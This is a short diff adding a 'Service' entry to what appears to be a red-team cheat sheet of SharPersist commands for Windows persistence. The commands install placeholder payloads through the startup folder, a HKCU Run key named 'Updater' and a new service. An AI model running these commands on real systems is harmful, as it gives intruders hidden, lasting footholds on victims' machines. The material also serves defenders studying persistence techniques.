@@ -28,3 +28,9 @@ SharPersist.exe -t startupfolder -c "C:\Windows\System32\WindowsPowerShell\v1.0\
 ```
 SharPersist.exe -t reg -c "C:\ProgramData\<payload>.exe" -a "/q /n" -k "hkcurun" -v "Updater" -m add 
 ```
+
+# Service
+
+```
+SharPersist.exe -t service -c "<path to payload>" -n <service name> -m add
+```
